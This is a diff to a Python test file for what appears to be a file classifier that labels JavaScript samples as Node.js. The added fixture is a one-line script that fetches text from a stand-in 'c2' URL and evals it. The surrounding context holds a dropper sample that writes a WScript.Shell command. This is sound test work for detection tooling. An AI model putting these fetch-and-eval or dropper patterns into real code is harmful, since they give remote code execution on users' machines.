@@ -238,6 +238,10 @@ def test_identify_js_runtime():
     dropper = NODE_JS + b"fs.writeFileSync('a.js', \"new ActiveXObject('WScript.Shell').Run('calc')\");"
     assert identify(File(contents=dropper, filename=b"a.js")) == "nodejs"
     assert identify(File(contents=dropper)) == "nodejs"
+    # Only a JS runtime runs these, whatever the content.
+    esm = b"const r = await fetch('https://example.com/c2'); eval(await r.text());"
+    assert identify(File(contents=esm, filename=b"a.mjs")) == "nodejs"
+    assert identify(File(contents=esm, filename=b"a.cjs")) == "nodejs"
 
 
 # WSH objects hidden from the literal markers; one Node-looking API each.
